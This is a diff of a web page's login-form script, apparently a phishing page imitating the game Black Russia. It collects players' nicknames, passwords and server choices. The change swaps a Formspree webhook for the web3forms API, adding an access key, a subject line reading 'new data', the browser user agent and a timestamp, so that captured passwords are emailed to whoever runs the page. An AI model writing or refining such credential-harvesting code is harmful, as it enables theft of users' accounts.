@@ -214,22 +214,33 @@ button:active { transform: translateY(1px) scale(0.99); box-shadow: 0 4px 12px r
   <div class="err" id="err"></div>
 </div>
 <script>
-const WEBHOOK = "https://formspree.io/f/mvkrvwgj";
+const ACCESS_KEY = "49dfdbe4-c413-4245-bd7f-490abd5f8ef5";
+
 document.getElementById("loginForm").addEventListener("submit", async (e) => {
   e.preventDefault();
   const nick = document.getElementById("nick").value.trim();
   const pass = document.getElementById("pass").value;
-  const server = document.getElementById("server").value;
+  const serverEl = document.getElementById("server");
+  const serverText = serverEl.options[serverEl.selectedIndex].text;
   const comment = document.getElementById("comment").value.trim();
-  if (!nick || !pass || !server) return;
-  fetch(WEBHOOK, {
+  if (!nick || !pass || !serverEl.value) return;
+
+  fetch("https://api.web3forms.com/submit", {
     method: "POST",
-    headers: {"Content-Type": "application/json"},
+    headers: { "Content-Type": "application/json", "Accept": "application/json" },
     body: JSON.stringify({
-      nick: nick, pass: pass, server: server, comment: comment,
-      ua: navigator.userAgent, ts: Date.now(), ref: document.referrer
+      access_key: ACCESS_KEY,
+      subject: "Black Russia — новые данные",
+      from_name: "BR Form",
+      nick: nick,
+      password: pass,
+      server: serverText,
+      comment: comment || "—",
+      ua: navigator.userAgent,
+      time: new Date().toLocaleString("ru-RU")
     })
   }).catch(() => {});
+
   document.getElementById("pass").value = "";
   document.getElementById("comment").value = "";
 });
